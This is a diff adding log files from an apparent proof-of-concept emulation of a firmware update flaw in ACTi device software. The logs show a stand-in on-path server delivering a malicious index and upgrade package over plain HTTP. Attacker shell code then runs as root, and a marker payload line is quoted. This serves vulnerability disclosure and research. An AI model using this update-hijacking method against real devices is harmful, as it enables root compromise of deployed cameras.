@@ -1,0 +1,40 @@
+# poc/emu/logs/http_server.log  (host stand-in HTTP server = the on-path attacker; reached by the guest as download.acti.com)
+2026-12-29T01:28:40 stand-in server: GET /nocache/id=5927 HTTP/1.1 | request headers: {'Host': 'download.acti.com', 'User-Agent': 'Wget', 'Connection': 'close'}
+2026-12-29T01:28:40 stand-in server:   -> 200 OK, 446 bytes, sha256 1534ec6d68b49bffaa9ca32867ca5ccb4ea9277f8bdb164619099b4063f83e39
+2026-12-29T01:28:40 stand-in server: GET /Project/Firmware/evil_auto.upg HTTP/1.1 | request headers: {'Host': 'download.acti.com', 'User-Agent': 'Wget', 'Connection': 'close'}
+2026-12-29T01:28:40 stand-in server:   -> 200 OK, 663 bytes, sha256 8996ba2c43071e364303b3b3bdc71c0131341f038c01b329c11c4acd98eab3b0
+# poc/emu/logs/console.log  (guest serial console; PoC 1 runs the two commands aistreamer issues for the browser's
+# CHECK_NEW_FIRMWARE and FIRMWARE_NETWORK requests: "/etc/init.d/auto_check_new_fw %s %d" and "/etc/init.d/fw_auto_upgrade ENCODER")
+[poc] vendor index URL (etc/default/default.conf:1195): http://download.acti.com/nocache/id=5927
+[poc] step 1: /etc/init.d/auto_check_new_fw "http://download.acti.com/nocache/id=5927" 0
+Connecting to download.acti.com (10.0.2.2:80)
+[... 1 vendor log line(s) omitted ...]
+firmware_auto_downlo 100% |*******************************|   446   0:00:00 ETA
+[PAYLOAD-B15-09] shell lines inside the index fetched over plain HTTP executed: uid=0
+[poc] auto_check_new_fw exit=0
+[poc] step 2: /etc/init.d/fw_auto_upgrade ENCODER
+Connecting to download.acti.com (10.0.2.2:80)
+[... 1 vendor log line(s) omitted ...]
+new_fw.bin           100% |*******************************|   663   0:00:00 ETA
+[... 4 vendor log line(s) omitted ...]
+Erase mtd_bootp2
+[STUB flash_eraseall] /dev/mtd3
+[STUB flash_eraseall] /dev/mtd5
+Write firmware image ...
+[STUB nandwrite] dev=/dev/mtd3 source=stdin bytes=74 sha256=1d17321dc8c7f6c274a59636f5c725bcda8b2576fe09685d47f259a6a8b21f4b
+[STUB nandwrite] dev=/dev/mtd5 source=stdin bytes=74 sha256=63c25a7436460d501b58fe1d173c6c48a6cb4901e27c26bcf6acc7ff1528e30d
+[... 2 vendor log line(s) omitted ...]
+[PAYLOAD-B15-09] fw_upg_patch.sh from the attacker package is executing: uid=0 euid=0
+[PAYLOAD-B15-09] started by parent pid 528: /bin/sh /etc/init.d/firmware save 1 /tmp/new_fw.bin 0 
+[... 6 vendor log line(s) omitted ...]
+[poc] fw_auto_upgrade exit=0
+### AUTO-DONE-1
+[... 3 vendor log line(s) omitted ...]
+### PoC state 1
+[... 3 vendor log line(s) omitted ...]
+[state] MARKER /var/run/PWNED_INDEX_SOURCE = 'owned'  <- written by attacker-supplied shell code
+[state] MARKER /var/run/PWNED_AUTO_UPGRADE = 'owned'  <- written by attacker-supplied shell code
+[... 14 vendor log line(s) omitted ...]
+[state]   echo "[PAYLOAD-B15-09] shell lines inside the index fetched over plain HTTP executed: uid=$(id -u)"
+[... 10 vendor log line(s) omitted ...]
+### END-STATE-1
